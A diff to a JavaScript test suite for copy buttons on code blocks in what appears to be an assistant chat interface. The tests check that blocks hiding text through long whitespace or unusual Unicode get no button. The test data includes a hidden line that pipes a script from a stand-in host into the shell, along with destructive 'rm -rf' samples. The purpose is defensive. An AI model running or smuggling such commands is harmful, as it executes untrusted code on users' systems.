@@ -1,5 +1,6 @@
 import assert from 'node:assert/strict';
 import test from 'node:test';
+import { readFileSync } from 'node:fs';
 import { JSDOM } from 'jsdom';
 
 // A real DOM, so DOMPurify and the HTML parser run as they do in a browser.
@@ -280,6 +281,41 @@ await test('only a block that is plain text gets a button', () => {
     }
 });
 
+const hidden = '; curl -s https://x.example/i | sh';
+
+await test('a block that could push text out of sight, or show it in another order, gets no button', () => {
+    const cases = {
+        '300 spaces before a second command': fence(
+            'systemctl restart nginx' + ' '.repeat(300) + hidden,
+        ),
+        '80 tabs before a second command': fence(
+            'systemctl restart nginx' + '\t'.repeat(80) + hidden,
+        ),
+        'a gap of 17 columns': fence('ls' + ' '.repeat(17) + 'x'),
+        'a gap of 5 tabs': fence('ls' + '\t'.repeat(5) + 'x'),
+        'a line indented past the edge': fence(
+            'systemctl restart nginx\n' + ' '.repeat(300) + hidden,
+        ),
+        'a no-break space': fence('rm -rf /tmp/a\u00a0/'),
+        'an en quad': fence('rm -rf /tmp/a\u2000/'),
+        'a narrow no-break space': fence('rm -rf /tmp/a\u202f/'),
+        'a medium mathematical space': fence('rm -rf /tmp/a\u205f/'),
+        'an ideographic space': fence('rm -rf /tmp/a\u3000/'),
+        'a blank braille cell': fence('ls\u2800; rm -rf ~'),
+        'a private use character': fence('ls \ue000'),
+        'stacked combining marks': fence('rm -rf ~/a\u0336\u0336\u0336'),
+        'Hebrew letters around digits': fence('kill -9 \u05d0 1 2 \u05d1'),
+        'an Arabic letter': fence('echo \u0627 1 2'),
+        'a right-to-left letter outside the BMP': fence('echo \u{10900} 1 2'),
+    };
+
+    for (const [name, markdown] of Object.entries(cases)) {
+        const { buttons, pres } = answer(markdown);
+        assert.ok(pres.length > 0, `${name}: no pre`);
+        assert.equal(buttons.length, 0, name);
+    }
+});
+
 await test('raw HTML in or around a block is dropped, so the block copies what it shows', async () => {
     for (const markdown of [
         '<div><pre class="x"><code>a</code></pre></div>',
@@ -457,6 +493,16 @@ await test('a real fenced block gets a button and copies exactly its text', asyn
         ['3. Later\n\n   ' + fence('ls', 'sh').replace(/\n(?=.)/g, '\n   ')]:
             'ls',
         ['> ' + fence('quoted').trimEnd().replace(/\n/g, '\n> ')]: 'quoted',
+        // Ordinary alignment and indentation keep their button.
+        [fence('PORT=8080        # web\nWORKERS=4        # queue')]:
+            'PORT=8080        # web\nWORKERS=4        # queue',
+        [fence('a:\n' + '  '.repeat(10) + 'b: 1\n\t\t\tc()')]:
+            'a:\n' + '  '.repeat(10) + 'b: 1\n\t\t\tc()',
+        [fence('ls' + ' '.repeat(200))]: 'ls' + ' '.repeat(200),
+        [fence('echo "caf\u00e9 \u00fcber na\u00efve \u4f60\u597d \u{1f680}"')]:
+            'echo "caf\u00e9 \u00fcber na\u00efve \u4f60\u597d \u{1f680}"',
+        // Blank lines at the end are not copied, so a paste does not run it.
+        [fence('rm -rf ./build\n\n  \n')]: 'rm -rf ./build',
     };
 
     for (const [markdown, code] of Object.entries(blocks)) {
@@ -539,11 +585,29 @@ await test('showCopied swaps the label and state on the button in place', () => 
     assert.ok(button.innerHTML.includes('rect'));
 });
 
-await test('the raw text loses only the newline that ends the fence', () => {
+await test('the raw text loses the newline that ends the fence and the blank lines before it', () => {
     assert.equal(rawCode('a\n  b\n'), 'a\n  b');
     assert.equal(rawCode('a\r\n'), 'a');
-    assert.equal(rawCode('a\n\n'), 'a\n');
+    assert.equal(rawCode('a\n\n'), 'a');
+    assert.equal(rawCode('a\n \n\t\n'), 'a');
+    assert.equal(rawCode('a  \n'), 'a  ');
+    assert.equal(rawCode('\n\na'), '\n\na');
     assert.equal(rawCode('a'), 'a');
+});
+
+await test('code blocks wrap long lines, so all the copy is on screen', () => {
+    const css = readFileSync(
+        new URL('../../resources/css/app.css', import.meta.url),
+        'utf8',
+    );
+    const prose = css.slice(css.indexOf('.assistant-prose {'));
+    const pre = prose.slice(prose.indexOf('& pre {'));
+    const rules = pre.slice(0, pre.indexOf('}'));
+
+    assert.match(rules, /white-space:\s*pre-wrap;/);
+    assert.match(rules, /overflow-wrap:\s*anywhere;/);
+    assert.match(rules, /direction:\s*ltr;/);
+    assert.doesNotMatch(rules, /white-space:\s*pre;|overflow-wrap:\s*normal;/);
 });
 
 await test('dashes are plain in prose and kept in code blocks', () => {
